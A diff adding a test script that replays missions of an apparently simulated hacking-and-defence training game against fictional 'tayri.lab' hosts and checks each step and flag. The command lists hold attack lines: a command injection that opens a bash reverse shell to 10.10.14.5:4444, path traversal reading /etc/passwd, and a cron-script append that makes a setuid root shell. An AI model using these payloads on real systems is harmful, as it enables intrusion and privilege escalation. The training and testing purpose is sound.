@@ -1,0 +1,72 @@
+/* Plays the newer missions step by step, typing what the hints say. For each step it checks that
+   the step is still open before its commands run and done right after, that wrong answers are
+   refused, and that the flag submitted at the end really appeared on screen. */
+import initSqlJs from '../node_modules/sql.js/dist/sql-wasm.js';
+import fs from 'node:fs';
+import { setSQL } from '../src/engine/web.js';
+setSQL(await initSqlJs({ wasmBinary: fs.readFileSync(new URL('../node_modules/sql.js/dist/sql-wasm.wasm', import.meta.url)) }));
+const { MISSIONS, TRACKS } = await import('../src/missions/missions.js');
+const { newWorld } = await import('../src/engine/kit.js');
+const { Shell } = await import('../src/engine/shell.js');
+const { Progress } = await import('../src/missions/state.js');
+const { strip } = await import('../src/engine/util.js');
+
+const find = (re) => (o) => 'answer ' + (o.match(re)?.[1] ?? 'NOT-FOUND');
+const until = (line, re) => ({ line, until: re }); const pw = (line, ...a) => ({ line, answers: a }); const bg = (line) => ({ line, bg: true });
+const FLAG = 'FLAG';
+/* per step: commands. A function gets all output so far of this step (and .all = whole mission). */
+const PLAY = {
+  'term-perms': [['ls -l shared', find(/-rw-rw-rw-.* (\S+)\n/)], [(o, m) => `chmod 640 shared/${m._open}`], [pw('ssh -i backup_key backup@files01', null)], ['chmod 600 backup_key'], ['ssh -i backup_key backup@files01'], ['chmod 600 vault.txt', 'cat vault.txt', FLAG]],
+  'term-services': [['top', find(/COMMAND\n\s*(\d+)/)], [(o, m) => `sudo kill ${m._pid}`], ['systemctl'], ['sudo systemctl start status-page'], ['ss -tulpn', find(/127\.0\.0\.1:(\d+)[^\n]*statuspage/)], [(o, m) => `curl http://localhost:${m._port}/`, FLAG]],
+  'term-crypto': [['base64 -d note.b64'], ['cd download', 'sha256sum -c SHA256SUMS', find(/(\S+): FAILED/), 'cd ..'], ['cd ~', pw('openssl enc -aes-256-cbc -pbkdf2 -a -in report.txt -out report.enc', 'my own words')], [(o) => pw('openssl enc -d -aes-256-cbc -pbkdf2 -a -in vault.enc', o.all.match(/vault\.enc is (\S+)/)[1]), FLAG]],
+  'recon-dns': [['dig tayri.lab NS'], ['dig @ns1.tayri.lab tayri.lab AXFR'], [(o) => find(/staging-old\S+\s+300\s+IN\s+A\s+(\S+)/)(o.all)], ['gobuster dir -u http://staging-old.tayri.lab -w /usr/share/wordlists/dirs.txt'], ['curl http://staging-old.tayri.lab/backup', 'curl http://staging-old.tayri.lab/backup/deploy-notes.txt', FLAG]],
+  'web-lfi': [['curl "http://shop.tayri.lab/download?file=stove.txt"'], ['curl "http://shop.tayri.lab/download?file=../../../../etc/passwd"'], [(o) => find(/^(\w+):.*:\/home\//m)(o.all)], ['curl "http://shop.tayri.lab/download?file=../config.php"'], [(o, m) => pw(`ssh ${m._user}@shop.tayri.lab`, o.all.match(/db_pass = "([^"]+)/)[1])], ['cat flag.txt', FLAG]],
+  'web-cmdi': [['curl -d "host=127.0.0.1" http://shop.tayri.lab/admin/ping'], ['curl -d "host=127.0.0.1; id" http://shop.tayri.lab/admin/ping'], [bg('nc -lvnp 4444')], [`curl --data-urlencode "host=127.0.0.1; bash -c 'bash -i >& /dev/tcp/10.10.14.5/4444 0>&1'" http://shop.tayri.lab/admin/ping`, 'WAIT'], [{ line: 'cat /var/www/flag.txt', second: true }, FLAG]],
+  'privesc-cron': [[pw('ssh deploy@shop.tayri.lab', 'dragon2025'), 'cat /etc/cron.d/*'], ['ls -l /opt/backup', find(/-rwxrwxrwx.* (\S+)\n/)], [`echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' >> /opt/backup/backup.sh`], [until('ls -l /tmp', /rws.*rootbash/)], ['/tmp/rootbash -p'], ['cat /root/root.txt', FLAG]],
+  'def-brute': [['ssh ops@web01', 'sudo grep "Failed password" /var/log/auth.log | grep -o "from [0-9.]*" | sort | uniq -c | sort -rn', find(/\d+ from (\S+)/)], [`sudo sed -i 's/maxretry = 500/maxretry = 5/' /etc/fail2ban/jail.local`], ['sudo systemctl enable --now fail2ban'], [(o, m) => until('sudo fail2ban-client status sshd', new RegExp('list:.*' + m._bad))], [`sudo sed -i 's/^PasswordAuthentication yes/PasswordAuthentication no/' /etc/ssh/sshd_config`, 'sudo systemctl restart ssh'], ['labcheck', FLAG]],
+  'def-persist': [['ssh ops@web01', 'sudo ss -tnp', find(/(203\S+):443[^\n]*agent/)], [(o) => `sudo kill ${o.all.match(/agent",pid=(\d+)/)[1]}`, until('sudo ss -tnp', /agent/)], ['cat /etc/cron.d/*', 'sudo rm /etc/cron.d/man-db-sync', 'sudo pkill -f .agent'], [`awk -F: '$3 == 0 {print $1}' /etc/passwd`, 'sudo userdel -r support'], ['cat ~/.ssh/authorized_keys', `sed -i '/kali/d' ~/.ssh/authorized_keys`], ['labcheck', FLAG]],
+  'def-ransom': [['ssh ops@files01 "sudo grep locked /var/log/syslog"', find(/by \w+ on (ws\d+)/)], [(o, m) => `sudo isolate ${m._src}`], ['ssh ops@files01', 'ls /srv/share'], [(o, m) => `cd /backup/${m._days[0]} && sha256sum -c SHA256SUMS; cd /backup/${m._days[1]} && sha256sum -c SHA256SUMS; cd /backup/${m._days[2]} && sha256sum -c SHA256SUMS`, (o, m) => { if ((o.match(/FAILED/g) || []).length !== 4) return 'answer checksums-wrong'; return 'answer ' + m._days[1]; }], ['sudo rm /srv/share/*.locked', (o, m) => `sudo cp /backup/${m._days[1]}/* /srv/share/`], ['labcheck', FLAG]],
+  'net-address': [['ip addr', find(/inet (10\.20\.5\.\d+)/)], ['ip route', find(/default via (\S+)/)], ['ping -c 3 10.20.5.1'], ['ip neigh', find(/10\.20\.5\.1 .*lladdr (\S+)/)], [(o, m) => `ip route get ${m._far}`, find(/^(\S+) via/m)], [(o, m) => `curl http://${m._far}/`, FLAG]],
+  'net-ports': [['ss -tulpn', find(/127\.0\.0\.1:(\d+)/)], ['nc -zv srv.tayri.lab 80', 'nc -zv srv.tayri.lab 81'], ['nmap srv.tayri.lab', find(/(\d+)\/tcp\s+filtered/)], ['nmap -p- srv.tayri.lab', find(/(\d{5})\/tcp\s+open/)], [(o, m) => `nc srv.tayri.lab ${m._odd}`, FLAG]],
+  'net-subnet': [['ipcalc 192.168.40.0/26', find(/Hosts\/Net:\s+(\d+)/)], [(o, m) => `ipcalc ${m._host}/26`, find(/Network:\s+([\d.]+)/)], [(o) => find(/[\s\S]*Broadcast:\s+(\S+)/)(o.all)], [(o, m) => `answer ${{ 25: '/27', 28: '27', 50: '/26', 100: '/25', 12: '/28' }[m._need]}`], ['ping -c 2 192.168.40.100', 'ip addr', 'ipcalc 192.168.40.70/29'], ['sudo ip addr del 192.168.40.70/29 dev eth0', 'sudo ip addr add 192.168.40.70/26 dev eth0'], ['curl http://192.168.40.100/', FLAG]],
+  'net-dns': [['dig www.tayri.lab', find(/CNAME\s+(\S+)/)], ['dig tayri.lab MX', find(/MX\s+10 (\S+)/)], [(o, m) => `dig -x ${m._rev}`, find(/PTR\s+(\S+\.lab)/)], ['curl http://intranet.tayri.lab/'], ['getent hosts intranet.tayri.lab', 'dig +short intranet.tayri.lab', find(/^(10\.10\.10\.35)$/m)], ['cat /etc/hosts', `sudo sed -i '/intranet/d' /etc/hosts`], ['curl http://intranet.tayri.lab/', FLAG]],
+  'net-route': [['traceroute www', (o) => 'answer ' + ((o.match(/^ ?\d+  /gm) || []).length - 1)], ['traceroute vault', find(/(\S+) \([\d.]+\)[^\n]*!N/)], ['ssh netadmin@r1', 'ip route'], ['sudo ip route add 10.3.0.0/24 via 10.12.0.2'], ['exit', 'traceroute vault'], ['curl http://10.3.0.10/', FLAG]],
+  'net-trouble': [['cat network-card.txt', 'ip link', find(/eth0:.*state (\w+)/)], ['sudo ip link set eth0 up', 'ping -c 2 10.50.0.1'], ['ping -c 2 198.51.100.10', 'ip route'], ['sudo ip route add default via 10.50.0.1', 'ping -c 2 198.51.100.10'], ['ping -c 1 news.tayri.lab', 'cat /etc/resolv.conf', (o) => `echo "nameserver ${o.all.match(/dns\s+(\S+)/)[1]}" | sudo tee /etc/resolv.conf`], ['curl http://news.tayri.lab/', FLAG]],
+  'pkt-handshake': [[bg('sudo tcpdump -n -c 3 host 10.10.10.20'), 'nc -zv 10.10.10.20 80', 'WAIT'], [bg('sudo tcpdump -n -c 2 port 81'), 'nc -zv 10.10.10.20 81', 'WAIT', find(/20\.81 > [^\n]*Flags (\[\S+\])/)], [bg('sudo tcpdump -n -c 3 port 8080'), 'nc -zv 10.10.10.20 8080', 'WAIT', (o) => 'answer ' + (o.match(/IP 10\.10\.10\.20\.8080 >/g) || []).length], [bg('sudo tcpdump -n -c 2 port 9000'), 'nc -zv 10.10.10.20 9000', 'WAIT', (o) => 'answer ' + (/\[R\.\]/.test(o) ? 'closed' : 'filtered')], [bg('sudo tcpdump -n -A -c 5 port 80'), 'curl http://10.10.10.20/', 'WAIT', FLAG]],
+  'pkt-cleartext': [['tcpdump -n -r cafe.pcap | head -20'], ['tcpdump -n -r cafe.pcap port 80', find(/IP (192\.168\.50\.\d+)\.\d+ >/)], ['tcpdump -n -A -r cafe.pcap port 80 | grep pass=', find(/pass=(\S+)/)], [`tshark -r cafe.pcap -Y 'tls.handshake.extensions_server_name' -T fields -e ip.src -e tls.handshake.extensions_server_name`, find(/(bank\S+)/)], [(o, m) => `curl -i -d "user=nora&pass=${m._pass}" http://shop.tayri.lab/login`, (o) => `curl -b "session=${o.match(/session=(\w+)/)[1]}" "http://shop.tayri.lab/invoice?id=1041"`, FLAG]],
+  'pkt-scan': [[`tcpdump -n -r dmz.pcap 'tcp[tcpflags] == tcp-syn' | awk '{print $3}' | cut -d. -f1-4 | sort | uniq -c | sort -rn`, find(/\d+ (\d+\.\d+\.\d+\.\d+)/)], [(o, m) => `tcpdump -n -r dmz.pcap 'src host ${m._bad} and tcp[tcpflags] == tcp-syn' | awk '{print $5}' | sort -u | wc -l`, find(/^(\d+)$/m)], [(o, m) => `tcpdump -n -r dmz.pcap 'dst host ${m._bad} and tcp[tcpflags] == (tcp-syn|tcp-ack)'`, (o) => 'answer ' + [...o.matchAll(/IP 10\.10\.10\.20\.(\d+) >/g)].map((x) => x[1]).find((x) => x !== '22' && x !== '80')], [(o, m) => `tshark -r dmz.pcap -Y 'http.request && ip.src == ${m._bad}' -T fields -e http.request.method -e http.request.uri`, find(/GET\s+(\S+\.sql)/)], [(o, m) => `tcpdump -n -A -r dmz.pcap 'src port ${m._door} and dst host ${m._bad}'`, FLAG]],
+  'pkt-beacon': [['tshark -r office.pcap -q -z conv,ip'], [`tcpdump -n -r office.pcap 'tcp[tcpflags] == tcp-syn and not dst net 198.51.100.0/24'`, find(/> (203\.\d+\.\d+\.\d+)\.443/)], [(o, m) => `tcpdump -ttt -n -r office.pcap 'dst host ${m._c2} and tcp[tcpflags] == tcp-syn'`, (o) => { const t = [...o.matchAll(/(\d\d):(\d\d):(\d\d)\.\d+ IP/g)][3]; return `answer ${+t[2] * 60 + +t[3]}`; }], [(o) => find(/ttt?|IP (10\.60\.0\.\d+)\.\d+ > 203/)(o.all.slice(o.all.lastIndexOf('reading')))], [(o, m) => `tshark -r office.pcap -Y 'dns.flags.response == 0 && ip.src == ${m._sick}' -T fields -e dns.qry.name`, find(/sync\.(\S+)/)], [`tshark -r office.pcap -Y 'dns.flags.response == 0 && dns.qry.name contains "sync"' -T fields -e dns.qry.name | cut -d. -f1 | tr -d '\\n' | xxd -r -p`, FLAG]],
+  'nd-firewall': [['nmap -p 22,5432 db01'], ['ssh ops@db01', 'sudo ufw status numbered', find(/\[ ?(\d+)\] 5432 .*Anywhere/)], ['sudo ufw deny from 10.10.14.0/24 to any port 5432'], ['sudo ufw delete 2', 'sudo ufw allow from 10.10.10.20 to any port 5432'], ['sudo ufw allow from 10.10.14.0/24 to any port 22', 'sudo ufw delete allow 22'], ['labcheck', FLAG]],
+  'nd-segment': [['ssh guest@laptop', 'nc -zv db 5432', 'exit'], ['ssh netadmin@router', 'sudo ufw status', find(/(\w+) \(routed\)/)], ['sudo ufw route allow from 10.30.10.0/24 to 10.30.20.10 port 80'], ['sudo ufw route allow from 10.30.10.5 to any port 22'], ['sudo ufw default deny routed'], ['exit', 'ssh guest@laptop', 'nc -zv db 5432'], ['labcheck', FLAG]],
+  'nd-arp': [['traceroute portal.tayri.lab', find(/ 1  \S+ \(([\d.]+)\)/)], ['ping -c 1 10.40.0.1', (o, m) => `ping -c 1 ${m._bad}`, 'ip neigh', (o) => { const M = [...o.matchAll(/lladdr (\S+)/g)].map((x) => x[1]); return 'answer ' + M.find((x, i) => M.indexOf(x) !== i); }], ['sudo tcpdump -n -c 2 arp'], ['cat inventory.csv', find(/gateway,10\.40\.0\.1,(\S+)/)], [(o, m) => `sudo ip neigh replace 10.40.0.1 lladdr ${m._mac} dev eth0 nud permanent`], ['traceroute portal.tayri.lab'], ['labcheck', FLAG]],
+};
+
+let bad = 0, steps = 0; const fail = (m, t) => { bad++; console.log(`  [${m.id}] ${t}`); };
+const only = process.argv[2]; const V = process.argv.includes('-v');
+for (const id of Object.keys(PLAY)) if (!MISSIONS.some((m) => m.id === id)) { bad++; console.log('unknown mission in PLAY:', id); }
+const older = fs.readFileSync(new URL('./play.mjs', import.meta.url), 'utf8'); for (const m of MISSIONS) if (!PLAY[m.id] && !older.includes(`'${m.id}': [`)) { bad++; console.log('no test plays this mission:', m.id); }
+const shown = MISSIONS.filter((m) => PLAY[m.id] && (!only || only === '-v' || m.id === only));
+async function play(m) {
+  const w = newWorld({ speed: 0.002 }), r = m.build(w), p = new Progress(w); await w.ready;
+  const mk = () => new Shell(w, w.hosts[r.entry.host], r.entry.user, {}); const sh = mk(); let sh2 = mk(), bgRun = null; let all = '';
+  const done = (i) => { try { return !!m.steps[i].check(p); } catch { return false; } };
+  if (PLAY[m.id].length !== m.steps.length) return fail(m, `has ${m.steps.length} steps but the script has ${PLAY[m.id].length}`);
+  m.steps.forEach((s, i) => { if (typeof s.do !== 'string' || !s.do || !s.hint) fail(m, `step ${i + 1} has no text or hint`); });
+  for (let i = 0; i < m.steps.length; i++) {
+    steps++; let o = ''; const say = (s) => { s = strip(String(s)); o += s; all += s; if (V) process.stdout.write(s); }; if (done(i)) fail(m, `step ${i + 1} is already done before the learner does it`);
+    if (m.steps[i].ask) { const e = { type: 'answer', v: 'surely wrong' }; w.emit('answer', e); if (done(i)) fail(m, `step ${i + 1} accepts a wrong answer`); if (m.steps[i].ask.nope == null || m.steps[i].ask.why == null) fail(m, `step ${i + 1} has no feedback text`); }
+    for (let cmd of PLAY[m.id][i]) {
+      if (typeof cmd === 'function') { const s = new String(o); s.all = all; s.match = (re) => o.match(re); cmd = cmd(Object.assign(s, {}), m); }
+      if (cmd === FLAG) { const f = o.match(/FLAG\{[^}]+\}/)?.[0]; if (f !== m._flag) fail(m, `step ${i + 1}: the flag did not appear on screen`); else w.emit('flag', { v: f, ok: true }); continue; }
+      if (cmd === 'WAIT') { await Promise.race([bgRun, new Promise((q) => setTimeout(q, 3000))]); continue; }
+      const c = typeof cmd === 'string' ? { line: cmd } : cmd; const A = [...(c.answers || [])]; const io = { out: say, prompt: async () => (A.length ? A.shift() : null), clear() {}, edit() {} }; if (V) say(`$ ${c.line}\n`);
+      if (c.bg) { sh2 = mk(); bgRun = sh2.exec(c.line, io); await new Promise((q) => setTimeout(q, 30)); continue; }
+      for (let t = 0; t < 60; t++) { const at = o.length; await (c.second ? sh2 : sh).exec(c.line, io); if (!c.until || c.until.test(o.slice(at))) break; await new Promise((q) => setTimeout(q, 25)); }
+    }
+    if (!done(i)) { fail(m, `step ${i + 1} stays open: ${m.steps[i].do.slice(0, 70)}\n${o.slice(-600)}`); break; }
+  }
+  w.dispose();
+}
+for (const m of shown) await play(m);
+for (const t of TRACKS) { const n = MISSIONS.filter((m) => m.track === t).length; if (n < 3) { bad++; } console.log(`${t.padEnd(20)} ${n} missions`); }
+console.log(`${shown.length} missions, ${steps} steps played, ${bad} problem(s)`); process.exit(bad ? 1 : 0);
